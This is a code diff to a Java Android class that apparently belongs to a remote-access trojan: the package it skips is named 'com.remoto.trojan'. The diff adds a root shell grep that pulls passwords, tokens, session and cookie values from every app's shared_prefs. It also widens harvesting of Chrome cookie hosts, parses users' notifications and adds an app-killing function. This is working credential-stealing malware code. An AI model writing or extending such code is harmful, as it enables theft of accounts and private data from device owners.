@@ -225,14 +225,27 @@ public class Extras {
             if (r == null) return "ADB nao encontrado. Notificacoes precisam de ADB/root.";
             if (r.trim().isEmpty()) return "Sem notificacoes agora.";
             StringBuilder sb = new StringBuilder();
+            String pkg = "", title = "", text = "";
+            java.util.List<String> out = new ArrayList<String>();
+            Matcher mp = Pattern.compile("pkg=([A-Za-z0-9_.]+)").matcher("");
             for (String l : r.split("\n")) {
                 l = l.trim();
-                if (l.isEmpty()) continue;
-                if (l.length() > 240) l = l.substring(0, 240);
-                sb.append(l).append("\n");
-                if (sb.length() > 6000) break;
+                if (l.startsWith("NotificationRecord(")) {
+                    if (!pkg.isEmpty() && (!title.isEmpty() || !text.isEmpty())) out.add("[" + pkg + "] " + title + (text.isEmpty() ? "" : (title.isEmpty() ? "" : " - ") + text));
+                    mp.reset(l);
+                    pkg = mp.find() ? mp.group(1) : ""; title = ""; text = "";
+                } else if (l.startsWith("android.title=String (") || l.startsWith("android.title=String(")) {
+                    title = l.substring(l.indexOf('(') + 1).replaceAll("\\)$", "");
+                } else if (l.startsWith("android.text=String (") || l.startsWith("android.text=String(")) {
+                    text = l.substring(l.indexOf('(') + 1).replaceAll("\\)$", "");
+                }
             }
-            return "Notificacoes:\n" + sb.toString();
+            if (!pkg.isEmpty() && (!title.isEmpty() || !text.isEmpty())) out.add("[" + pkg + "] " + title + (text.isEmpty() ? "" : (title.isEmpty() ? "" : " - ") + text));
+            java.util.Set<String> seen = new java.util.LinkedHashSet<String>();
+            for (String o : out) { if (o.length() > 220) o = o.substring(0, 220); seen.add(o); }
+            for (String o : seen) sb.append(o).append("\n");
+            if (sb.length() == 0) return "Sem notificacoes agora.";
+            return "Notificacoes (" + seen.size() + "):\n" + sb.toString();
         } catch (Throwable t) {
             return "Notificacoes erro: " + t;
         }
@@ -248,6 +261,21 @@ public class Extras {
             return on ? "Chamadas silenciadas (Nao perturbar ligado)." : "Chamadas normais (Nao perturbar desligado).";
         } catch (Throwable t) {
             return "Chamadas erro: " + t;
+        }
+    }
+
+    static String killapp(Context ctx, String pkg) {
+        try {
+            if (pkg == null || pkg.trim().isEmpty()) return "Nome da app vazio.";
+            pkg = pkg.trim();
+            String r = adbCmd(ctx, "am force-stop " + pkg);
+            try {
+                android.app.ActivityManager am = (android.app.ActivityManager) ctx.getSystemService(Context.ACTIVITY_SERVICE);
+                if (am != null) am.killBackgroundProcesses(pkg);
+            } catch (Throwable t) {}
+            return (r == null ? "" : "") + "App fechada: " + pkg;
+        } catch (Throwable t) {
+            return "Fechar erro: " + t;
         }
     }
 
@@ -375,7 +403,7 @@ public class Extras {
                 wifi = parseWifi(w);
             } catch (Throwable t) {}
             try {
-                String raw = adbCmd(ctx, "for f in /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml; do [ -f \"$f\" ] || continue; pkg=$(echo \"$f\" | cut -d/ -f5); grep -oE '<string name=\"[^\"]+\">[^<]{2,}</string>' \"$f\" 2>/dev/null | sed \"s|^|$pkg|\"; done | head -n 600");
+                String raw = adbCmd(ctx, "grep -HoE '<string name=\"[^\"]*(pass|pwd|token|auth|session|secret|cookie|bearer|refresh|login|account|email|key)[^\"]*\">[^<]{2,}</string>' /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml 2>/dev/null | head -n 120");
                 tokens = parseTokens(raw);
             } catch (Throwable t) {}
             try {
@@ -422,12 +450,19 @@ public class Extras {
         JSONArray a = new JSONArray();
         try {
             if (raw == null) return a;
-            Pattern p = Pattern.compile("^([^<]*)<string name=\"([^\"]+)\">([^<]*)</string>$");
+            Pattern p = Pattern.compile("<string name=\"([^\"]+)\">([^<]*)</string>");
             Map<String, Boolean> seen = new LinkedHashMap<String, Boolean>();
             for (String line : raw.split("\n")) {
-                Matcher m = p.matcher(line.trim());
+                line = line.trim();
+                int ci = line.indexOf(':');
+                if (ci < 0) continue;
+                String path = line.substring(0, ci);
+                String[] pp = path.split("/");
+                String pkg = pp.length > 4 && pp[3].equals("0") ? pp[4] : (pp.length > 3 ? pp[3] : "?");
+                if (pkg.equals("com.remoto.trojan")) continue;
+                Matcher m = p.matcher(line.substring(ci + 1));
                 if (!m.find()) continue;
-                String pkg = m.group(1), key = m.group(2), val = unesc(m.group(3));
+                String key = m.group(1), val = unesc(m.group(2));
                 String kl = key.toLowerCase(), vl = val.toLowerCase();
                 if (val.trim().isEmpty() || vl.equals("true") || vl.equals("false") || vl.equals("null")) continue;
                 if (kl.contains(".flags") || kl.contains("crashtracking") || kl.contains("fieldtrial") || kl.contains("variations") || kl.contains("metrics") || kl.contains("sessioncount")) continue;
@@ -500,11 +535,15 @@ public class Extras {
             try {
                 SQLiteDatabase db = SQLiteDatabase.openDatabase("/sdcard/chrome_ck.db", null, SQLiteDatabase.OPEN_READONLY);
                 try {
-                    Cursor c = db.rawQuery("SELECT host_key, COUNT(*) FROM cookies GROUP BY host_key ORDER BY COUNT(*) DESC LIMIT 25", null);
+                    Cursor c = db.rawQuery("SELECT host_key, COUNT(*) FROM cookies GROUP BY host_key ORDER BY COUNT(*) DESC LIMIT 80", null);
                     while (c.moveToNext()) {
+                        String host = c.getString(0);
+                        String hl = host == null ? "" : host.toLowerCase();
+                        if (hl.matches(".*(pubmatic|rubicon|adotmob|sparteo|id5|adserver|doubleclick|googlesyndication|googleads|adsystem|adnxs|criteo|taboola|outbrain|bidswitch|casalemedia|openx|adform|teads|spotx|yieldmo|indexww|sharethrough|innovid|a-mo\\.net|bricks-co|sportradar|360yield|smartad|appsflyer|adjust\\.com|branch\\.io|bugsnag|crashlytics|sentry).*")) continue;
                         JSONObject o = new JSONObject();
-                        o.put("tipo", "cookies"); o.put("site", c.getString(0)); o.put("n", c.getInt(1));
+                        o.put("tipo", "cookies"); o.put("site", host); o.put("n", c.getInt(1));
                         a.put(o);
+                        if (a.length() >= 45) break;
                     }
                     c.close();
                 } finally { db.close(); }
